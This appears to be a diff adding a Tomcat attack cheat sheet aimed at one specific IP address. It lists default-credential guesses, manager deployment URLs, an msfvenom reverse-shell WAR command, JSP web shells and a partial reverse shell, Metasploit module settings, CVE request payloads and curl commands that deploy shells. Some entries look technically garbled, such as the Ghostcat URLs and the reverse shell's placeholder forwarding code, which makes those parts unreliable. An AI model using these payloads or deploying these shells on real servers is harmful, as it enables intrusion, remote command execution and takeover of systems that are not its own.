@@ -1,0 +1,190 @@
+Apache Tomcat Exploitation Payloads
+====================================
+
+TARGET INFORMATION:
+-------------------
+IP: 104.26.0.181
+Port: 8080
+Admin Interface: /admin/j_security_check (403 Forbidden)
+
+MANAGER APP ACCESS:
+-------------------
+http://104.26.0.181:8080/manager/html
+http://104.26.0.181:8080/manager/status
+http://104.26.0.181:8080/manager/text/list
+http://104.26.0.181:8080/manager/text/deploy?path=/shell
+http://104.26.0.181:8080/manager/text/undeploy?path=/shell
+
+HOST MANAGER:
+------------
+http://104.26.0.181:8080/host-manager/html
+http://104.26.0.181:8080/host-manager/text/list
+
+DEFAULT CREDENTIALS:
+--------------------
+admin:admin
+admin:password
+admin:
+admin:tomcat
+tomcat:tomcat
+tomcat:admin
+root:root
+root:password
+manager:manager
+manager:password
+admin:manager
+admin:tomcat
+tomcat:admin
+admin:admin123
+admin:123456
+admin:password123
+tomcat:tomcat123
+
+WAR FILE DEPLOYMENT:
+--------------------
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=YOUR_IP LPORT=4444 -f war > shell.war
+
+Deploy via Manager:
+POST /manager/html/upload HTTP/1.1
+Host: 104.26.0.181:8080
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary
+
+------WebKitFormBoundary
+Content-Disposition: form-data; name="deployWar"; filename="shell.war"
+Content-Type: application/octet-stream
+
+[WAR file content]
+------WebKitFormBoundary--
+
+JSP WEBSHELLS:
+--------------
+Basic JSP Shell:
+<%@ page import="java.io.*" %>
+<%
+String cmd = request.getParameter("cmd");
+if(cmd != null) {
+    Process p = Runtime.getRuntime().exec(cmd);
+    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+    String line;
+    while((line = br.readLine()) != null) {
+        out.println(line);
+    }
+}
+%>
+
+Advanced JSP Shell:
+<%@ page import="java.util.*,java.io.*" %>
+<%
+String cmd = request.getParameter("cmd");
+if(cmd != null) {
+    String output = "";
+    try {
+        Process p = Runtime.getRuntime().exec(cmd);
+        BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+        String line;
+        while((line = br.readLine()) != null) {
+            output += line + "\n";
+        }
+    } catch(Exception e) {
+        output = e.toString();
+    }
+    out.println("<pre>" + output + "</pre>");
+}
+%>
+
+JSP Reverse Shell:
+<%@ page import="java.io.*,java.net.*" %>
+<%
+String host = request.getParameter("host");
+String port = request.getParameter("port");
+if(host != null && port != null) {
+    Socket s = new Socket(host, Integer.parseInt(port));
+    Process p = Runtime.getRuntime().exec("/bin/sh");
+    InputStream pi = p.getInputStream();
+    InputStream pe = p.getErrorStream();
+    InputStream si = s.getInputStream();
+    OutputStream po = p.getOutputStream();
+    OutputStream so = s.getOutputStream();
+    // Shell forwarding code here
+}
+%>
+
+METASPLOIT TOMCAT MODULES:
+--------------------------
+auxiliary/scanner/http/tomcat_mgr_login
+- Set RHOSTS to 104.26.0.181
+- Set RPORT to 8080
+- Set USERNAME and PASSWORD files
+- Set STOP_ON_SUCCESS to true
+
+exploit/multi/http/tomcat_mgr_deploy
+- Set RHOSTS to 104.26.0.181
+- Set RPORT to 8080
+- Set USERNAME and PASSWORD
+- Set PATH to /manager/html
+- Set payload (java/meterpreter/reverse_tcp)
+
+exploit/multi/http/tomcat_mgr_upload
+- Set RHOSTS to 104.26.0.181
+- Set RPORT to 8080
+- Set USERNAME and PASSWORD
+- Set PATH to /manager/html
+
+CVE-2017-12615 (PUT Method):
+-----------------------------
+PUT /shell.jsp/ HTTP/1.1
+Host: 104.26.0.181:8080
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 200
+
+<%@ page import="java.io.*" %>
+<%
+String cmd = request.getParameter("cmd");
+Process p = Runtime.getRuntime().exec(cmd);
+BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+String line;
+while((line = br.readLine()) != null) {
+    out.println(line);
+}
+%>
+
+CVE-2019-0232 (CGI Servlet):
+-----------------------------
+http://104.26.0.181:8080/cgi-bin/test.cmd?cmd=whoami
+http://104.26.0.181:8080/cgi-bin/test.sh?cmd=id
+
+CVE-2020-1938 (Ghostcat):
+--------------------------
+http://104.26.0.181:8080/AJP13/read?file=WEB-INF/web.xml
+http://104.26.0.181:8080/AJP13/read?file=WEB-INF/classes/application.properties
+
+DIRECTORY ENUMERATION:
+----------------------
+http://104.26.0.181:8080/
+http://104.26.0.181:8080/docs/
+http://104.26.0.181:8080/examples/
+http://104.26.0.181:8080/ROOT/
+http://104.26.0.181:8080/manager/
+http://104.26.0.181:8080/host-manager/
+http://104.26.0.181:8080/admin/
+http://104.26.0.181:8080/status/
+
+CURL COMMANDS:
+--------------
+curl -u admin:admin http://104.26.0.181:8080/manager/text/list
+curl -X PUT http://104.26.0.181:8080/shell.jsp/ -d "<%@ page import=\"java.io.*\" %>..."
+curl -T shell.war http://admin:admin@104.26.0.181:8080/manager/text/deploy?path=/shell
+
+
+
+
+
+
+
+
+
+
+
+
+
+
